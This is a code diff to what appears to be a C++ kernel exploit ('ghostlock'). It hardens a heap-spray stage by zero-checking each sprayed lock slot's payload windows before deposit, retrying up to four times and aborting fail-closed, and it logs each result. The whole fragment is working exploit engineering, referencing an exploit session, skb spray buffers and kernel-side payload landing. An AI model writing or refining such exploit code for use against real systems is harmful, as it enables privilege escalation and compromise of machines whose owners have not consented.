@@ -170,6 +170,9 @@ namespace ghostlock::route {
         std::atomic<int> g_lockzero_slots{0};
         constexpr int kLockzeroBudget = 44;
 
+        /* pass6.1: bounded zero-check attempts per deposit (fail-closed after). */
+        constexpr int kLockSlotZeroAttempts = 4;
+
         /* Fresh lock slot per armed walk (see attack::spray_lock_slot). The
          * rotation counter is process-wide; the budget gate above keeps it
          * under kSprayLockSlotRotation. */
@@ -394,7 +397,38 @@ namespace ghostlock::route {
         uintptr_t lockslot = 0;
         if (lockslot_ok) {
             const uintptr_t sbase = session::g_exploit_session.heap.current.base;
-            lockslot = next_lock_slot(sbase);
+            /* pass6.1, trial-1 H1: zero-check every candidate slot's payload
+             * source windows before it is deposited (the kernel-side landing is
+             * per-4K-page and unverified - DIAGNOSIS6.md §2). Nonzero =>
+             * `lock_slot_zerocheck=fail off=<slot-relative byte>` and the next
+             * fresh slot; bounded attempts, then a fail-closed abort - never
+             * proceed with a non-zero slot. */
+            uintptr_t last_slot = 0;
+            const auto pick = attack::pick_lock_slot(
+                sbase, [&]() -> uintptr_t { return next_lock_slot(sbase); },
+                [&last_slot](std::uintptr_t slot, std::size_t bad_off) {
+                    last_slot = slot;
+                    if (bad_off == attack::kSlotZeroUnknown) {
+                        pr_warning("pselect lock_slot_zerocheck=fail off=unmapped "
+                                   "slot=%016zx\n",
+                                   (size_t) slot);
+                    } else {
+                        pr_warning("pselect lock_slot_zerocheck=fail off=%zu "
+                                   "slot=%016zx\n",
+                                   bad_off, (size_t) slot);
+                    }
+                },
+                session::g_exploit_session.heap.skb_buffer.get(),
+                kernel::SKB_SEND_SIZE, kLockSlotZeroAttempts);
+            if (!pick.ok) {
+                pr_warning("pselect deposit_check mode=abort va=%016zx "
+                           "class=sprayed reason=lock-slot-nonzero name=lock\n",
+                           (size_t) last_slot);
+                return -1;
+            }
+            lockslot = pick.slot;
+            pr_info("pselect lock_slot_zerocheck=ok slot=%016zx\n",
+                    (size_t) lockslot);
             if (lockslot < sbase ||
                 lockslot > sbase + kernel::SKB_SEND_SIZE -
                                    attack::kSprayLockSlotSpan) {
